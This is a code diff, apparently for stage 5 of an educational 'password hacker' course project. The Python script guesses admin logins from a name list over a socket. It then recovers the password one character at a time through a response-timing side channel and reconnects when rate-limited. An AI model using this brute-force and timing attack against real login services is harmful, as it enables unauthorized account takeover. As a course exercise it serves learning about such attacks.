@@ -28,9 +28,20 @@
 #   5. Repeat until you receive the 'success' message.
 #   6. Finally, your program should print the combination of login and password in JSON format.
 
+# Stage 5:
+# The server sends a 'wrong password' message if an exception occurs.
+# Use the tine to get a response to distinguish between a real incorrect password
+# and the exception that occurs on a partial initial match.
+# Your algorithm is the following:
+#   1. Try all logins with any password.
+#   2. When you find the login, try out every possible password of length 1.
+#   3. When a wrong password message takes a long time to come back, you know that you found the first character of the password.
+#   4. Use the found login and the found letter to find the second letter of the password.
+#   5. Repeat until you receive the 'success' message.
+#   6. Finally, your program should print the combination of login and password in JSON format.
 
-from datetime import datetime
-import itertools
+
+import datetime as dt
 import json
 import logging
 import socket
@@ -43,6 +54,7 @@ NAMES_FILE = '../data/hyperskill_admin_names.txt'
 LOG_FILE = './log.txt'
 SYMBOL_SET = string.ascii_letters + string.digits
 DUMMY_PASSWORD = 'foo'
+LONG_RESPONSE_TIME = dt.timedelta(microseconds=50_000)  # 1/20 of a second, in microseconds
 
 def reconnect(hostname, port, old_socket=None):
     if old_socket:
@@ -59,9 +71,10 @@ def set_logger(file = './log.txt', level=logging.INFO, reset=False):
     logging.basicConfig(filename=file, filemode=mode, level=level)
 
 
+log_start_time = dt.datetime.now()
 set_logger(file=LOG_FILE, level=logging.DEBUG, reset=True)
 logger = logging.getLogger(__name__)
-logger.info(f'Started logging at {datetime.now().strftime("%Y-%m-%d %H:%M:%S")}')
+logger.info(f'Started logging at {log_start_time.strftime("%Y-%m-%d %H:%M:%S")}')
 
 hostname = sys.argv[1]
 port = int(sys.argv[2])
@@ -77,26 +90,24 @@ server_socket.connect((hostname, port))
 with open(NAMES_FILE, 'r') as f:
     while not user_found:
         user_name = f.readline(BUFFER_SIZE).strip()
+        if user_name == '':
+            break
         # Build JSON login request
         request['login'] = user_name
         logger.debug(request)
         # Guts of loop stay the same
-        tried_this_one = False
-        while not tried_this_one:
+        while True:
             server_socket.send(json.dumps(request).encode())
             response = json.loads(server_socket.recv(BUFFER_SIZE).decode())
             logger.debug(response)
             if response['result'] == 'Wrong password!':
                 user_found = True
-                tried_this_one = True
+                break
             elif response['result'] == 'Too many attempts to connect!':
                 server_socket = reconnect(hostname, port, server_socket)
                 logger.debug('Reconnecting')
             else:
-                tried_this_one = True
-
-        if user_found:
-            break
+                break
 
 if not user_found:
     print('No admin user found')
@@ -115,8 +126,14 @@ else:
                 request['password'] = password
                 logger.debug(request)
                 while True:
-                    server_socket.send(json.dumps(request).encode())
-                    response = json.loads(server_socket.recv(BUFFER_SIZE).decode())
+                    encoded_request = json.dumps(request).encode()
+                    send_time = dt.datetime.now()
+                    server_socket.send(encoded_request)
+                    encoded_response = server_socket.recv(BUFFER_SIZE)
+                    recv_time = dt.datetime.now()
+                    response = json.loads(encoded_response.decode())
+                    delta_t = recv_time - send_time
+                    logger.debug(f'Response time: {delta_t}')
                     logger.debug(response)
                     if response['result'] == 'Connection success!':
                         password_found = True
@@ -127,11 +144,10 @@ else:
                         server_socket = reconnect(hostname, port, server_socket)
                         logger.debug('Reconnecting')
                         continue
-                    elif response['result'] == 'Exception happened during login':
-                        partial_password = password
-                        have_next_partial = True
-                        break
                     elif response['result'] == 'Wrong password!':
+                        if delta_t >= LONG_RESPONSE_TIME:
+                            partial_password = password
+                            have_next_partial = True
                         break
                     elif response['result'] == 'Bad request!':
                         raise Exception('Bad request!')
@@ -140,6 +156,8 @@ else:
 
                 if password_found or have_next_partial:
                     break
+
+            break
 
     if password_found:
         json_request = json.dumps(request)
